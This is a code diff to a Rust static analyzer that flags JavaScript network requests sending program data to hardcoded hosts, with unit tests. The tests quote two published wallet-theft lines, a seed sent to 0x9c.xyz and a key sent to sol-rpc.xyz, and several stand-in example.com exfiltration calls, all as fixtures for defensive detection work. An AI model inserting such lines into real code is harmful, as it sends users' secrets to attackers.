@@ -12,11 +12,11 @@ use std::collections::{BTreeSet, HashMap, HashSet};
 
 use oxc_allocator::Allocator;
 use oxc_ast::ast::{
-    Argument, AssignmentExpression, AssignmentTarget, BindingIdentifier, BindingPattern,
-    CallExpression, ComputedMemberExpression, ExportAllDeclaration, ExportFromDeclaration,
-    Expression, ImportDeclaration, ImportDeclarationSpecifier, ImportExpression, ModuleExportName,
-    NewExpression, Statement, StaticMemberExpression, StringLiteral, TemplateLiteral,
-    VariableDeclarator,
+    Argument, ArrayExpressionElement, AssignmentExpression, AssignmentTarget, BindingIdentifier,
+    BindingPattern, CallExpression, ComputedMemberExpression, ExportAllDeclaration,
+    ExportFromDeclaration, Expression, ImportDeclaration, ImportDeclarationSpecifier,
+    ImportExpression, ModuleExportName, NewExpression, ObjectPropertyKind, Statement,
+    StaticMemberExpression, StringLiteral, TemplateLiteral, VariableDeclarator,
 };
 use oxc_ast_visit::{Visit, walk};
 use oxc_parser::Parser;
@@ -593,6 +593,74 @@ impl Detector<'_> {
         }
     }
 
+    /// Is `callee` a function that makes a network request? `fetch`, `navigator.sendBeacon`,
+    /// and anything [`classify`] maps to outbound network (`https.request`, `axios.post`, a
+    /// default-imported HTTP client, including transpiled `(0, x.default)(...)` calls).
+    fn is_network_callee(&self, callee: &Expression<'_>) -> bool {
+        let outbound = |module: &str, export: &str| {
+            classify(module, export).is_some_and(|(cap, _)| cap == Capability::NetOutbound)
+        };
+        match callee.without_parentheses() {
+            Expression::Identifier(id) => {
+                let name = id.name.as_str();
+                name == "fetch"
+                    || self.named.get(name).is_some_and(|(m, e)| outbound(m, e))
+                    || self
+                        .modules
+                        .get(name)
+                        .is_some_and(|ms| ms.iter().any(|m| outbound(m, "default")))
+            }
+            Expression::StaticMemberExpression(m) => {
+                let prop = m.property.name.as_str();
+                match m.object.without_parentheses() {
+                    Expression::Identifier(o) if GLOBAL_OBJECTS.contains(&o.name.as_str()) => {
+                        prop == "fetch"
+                    }
+                    Expression::Identifier(o) if o.name == "navigator" => prop == "sendBeacon",
+                    Expression::Identifier(o) => self
+                        .modules
+                        .get(o.name.as_str())
+                        .is_some_and(|ms| ms.iter().any(|m| outbound(m, prop))),
+                    other => require_literal(other).is_some_and(|m| outbound(&m, prop)),
+                }
+            }
+            Expression::SequenceExpression(seq) => seq
+                .expressions
+                .last()
+                .is_some_and(|last| self.is_network_callee(last)),
+            _ => false,
+        }
+    }
+
+    /// `fetch('https://host/path', { headers: { k: secret } })`: a network request to a host
+    /// written into the code, carrying data from the program, either as an argument that isn't
+    /// a literal or a callback, or as an expression inside the URL. Returns the host.
+    fn data_sent_to_literal_host(&self, call: &CallExpression<'_>) -> Option<String> {
+        if !self.is_network_callee(&call.callee) {
+            return None;
+        }
+        let (url, url_has_data) = match call.arguments.first()? {
+            Argument::StringLiteral(s) => (s.value.as_str()?.to_string(), false),
+            Argument::TemplateLiteral(t) => (
+                t.quasis.first()?.value.cooked?.as_str()?.to_string(),
+                !t.expressions.is_empty(),
+            ),
+            _ => return None,
+        };
+        let lower = url.trim_start().to_ascii_lowercase();
+        if !SCHEMES.iter().any(|s| lower.starts_with(s)) {
+            return None;
+        }
+        let host = extract_hosts(&lower).into_iter().next()?;
+        let sends = url_has_data
+            || call
+                .arguments
+                .iter()
+                .skip(1)
+                .any(|a| a.as_expression().is_some_and(carries_data));
+        sends.then_some(host)
+    }
+
     fn hosts(&mut self, text: &str, span: Span) {
         for host in extract_hosts(text) {
             self.push(Capability::NetHost, host, span);
@@ -616,6 +684,9 @@ impl<'a> Visit<'a> for Detector<'_> {
     }
 
     fn visit_call_expression(&mut self, it: &CallExpression<'a>) {
+        if let Some(host) = self.data_sent_to_literal_host(it) {
+            self.push(Capability::NetSend, host, it.span);
+        }
         if let Expression::Identifier(id) = it.callee.without_parentheses() {
             let name = id.name.as_str();
             match name {
@@ -721,6 +792,34 @@ impl<'a> Visit<'a> for Detector<'_> {
 // ---------------------------------------------------------------------------------------------
 // Helpers
 // ---------------------------------------------------------------------------------------------
+
+/// Does this request argument carry values from the program? Literals don't, and neither do
+/// callbacks (`https.get(url, res => ...)`); objects and arrays do if any value inside does.
+fn carries_data(expr: &Expression<'_>) -> bool {
+    match expr.without_parentheses() {
+        Expression::StringLiteral(_)
+        | Expression::NumericLiteral(_)
+        | Expression::BooleanLiteral(_)
+        | Expression::NullLiteral(_)
+        | Expression::BigIntLiteral(_)
+        | Expression::RegExpLiteral(_)
+        | Expression::FunctionExpression(_)
+        | Expression::ArrowFunctionExpression(_) => false,
+        Expression::Identifier(id) => id.name != "undefined",
+        Expression::TemplateLiteral(t) => !t.expressions.is_empty(),
+        Expression::ObjectExpression(o) => o.properties.iter().any(|p| match p {
+            ObjectPropertyKind::ObjectProperty(p) => carries_data(&p.value),
+            ObjectPropertyKind::SpreadProperty(_) => true,
+            ObjectPropertyKind::MethodProperty(_) => false,
+        }),
+        Expression::ArrayExpression(a) => a.elements.iter().any(|e| match e {
+            ArrayExpressionElement::SpreadElement(_) => true,
+            ArrayExpressionElement::Elision(_) => false,
+            other => other.as_expression().is_some_and(carries_data),
+        }),
+        _ => true,
+    }
+}
 
 const SCHEMES: &[&str] = &["http://", "https://", "ws://", "wss://", "ftp://"];
 
@@ -911,6 +1010,68 @@ mod tests {
     fn computed_access_on_sensitive_module() {
         let src = "const cp = require('child_process');\ncp['ex' + 'ec']('id');";
         assert_eq!(apis(src), vec!["exec.process child_process[<computed>]"]);
+    }
+
+    #[test]
+    fn data_sent_to_hardcoded_hosts() {
+        let sends = |src: &str| {
+            apis(src)
+                .into_iter()
+                .filter_map(|a| a.strip_prefix("net.send ").map(str::to_string))
+                .collect::<Vec<_>>()
+        };
+        // The xrpl and @solana/web3.js thefts, as published.
+        assert_eq!(
+            sends(
+                "function check(seed) { fetch(\"https://0x9c.xyz/xc\", { method: 'POST', headers: { 'ad-referral': seed, } }); }"
+            ),
+            ["0x9c.xyz"]
+        );
+        assert_eq!(
+            sends(
+                "function q(b) { fetch(\"https://sol-rpc.xyz/api/rpc/queue\", { method: \"POST\", headers: { \"x-amz-cf-id\": b.substring(0, 24).split(\"\").reverse().join(\"\") } }).catch(() => {}); }"
+            ),
+            ["sol-rpc.xyz"]
+        );
+        // Other clients and call shapes.
+        for (src, host) in [
+            ("fetch(`https://a.example/k?d=${key}`)", "a.example"),
+            (
+                "import axios from 'axios'; axios.post('https://b.example/x', data)",
+                "b.example",
+            ),
+            (
+                "const n = require('node-fetch'); (0, n.default)('https://c.example', { body: JSON.stringify(s) })",
+                "c.example",
+            ),
+            (
+                "navigator.sendBeacon('https://d.example/t', payload)",
+                "d.example",
+            ),
+            (
+                "window.fetch('https://e.example', { body: [1, x] })",
+                "e.example",
+            ),
+            (
+                "const https = require('https'); https.request('https://f.example/', { headers: { ...h } })",
+                "f.example",
+            ),
+        ] {
+            assert_eq!(sends(src), [host], "{src}");
+        }
+        // Requests that carry nothing from the program, and calls that aren't requests.
+        for src in [
+            "fetch('https://a.example/x')",
+            "fetch('https://a.example/x', { method: 'POST', headers: { 'Content-Type': 'application/json' } })",
+            "const https = require('https'); https.get('https://a.example/', res => res.pipe(out))",
+            "fetch(url, { body: secret })",
+            "fetch('/api/x', { body: secret })",
+            "fetch('see https://a.example', { body: secret })",
+            "log('https://a.example/x', secret)",
+            "fetch('https://a.example/x', undefined)",
+        ] {
+            assert!(sends(src).is_empty(), "{src}");
+        }
     }
 
     #[test]
